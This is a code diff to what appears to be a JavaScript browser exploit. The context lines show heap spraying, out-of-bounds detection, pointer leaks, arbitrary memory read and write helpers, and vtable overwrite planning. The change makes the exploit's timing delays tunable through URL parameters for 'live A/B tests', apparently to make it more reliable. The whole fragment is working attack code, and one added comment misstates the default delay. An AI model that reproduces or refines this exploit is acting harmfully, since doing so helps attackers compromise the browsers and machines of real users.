@@ -207,13 +207,38 @@ function fr_sync_write_pair(addrLo, addrHi, from, to, label) {
   fr_sync_cycle({ from, to, targetLo: addrLo, targetHi: addrHi, label });
 }
 
+// Yield delay after an async redirect. Was a fixed 80 ms per redirect
+// (~1.4 s across the client walk). Tunable from the URL for live A/B tests:
+//   ?fryield=<ms>  (default 10, was 80)
+const FR_YIELD_MS = (function () {
+  try {
+    const m = /[?&]fryield=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 20;
+  }
+})();
+
+const FR_STAGE_DELAY_MS = (function () {
+  try {
+    const m = /[?&]fr(?:stage)?delay=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 20;
+  }
+})();
+
 function fr_yield(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
-  await fr_yield(80);
+  await fr_yield(FR_YIELD_MS);
 }
 
 function fr_read_memory(address, length, label) {
@@ -587,6 +612,7 @@ function fr_init_stage_two() {
     fr_log('S2-X', e.name);
   }
   setTimeout(function () {
+    /* Delay was a fixed 100 ms; tune from URL: ?frdelay=<ms> (default 20). */
     fr_corrupted = fr_spray[0][fr_hit_string];
     if (fr_corrupted.length <= 824) {
       fr_abort('no-OOB');
@@ -605,7 +631,7 @@ function fr_init_stage_two() {
       fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
     }
     fr_init_walk();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_init_stage_one() {
@@ -650,7 +676,7 @@ function fr_init_stage_one() {
     }
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
     fr_init_stage_two();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_prepare() {
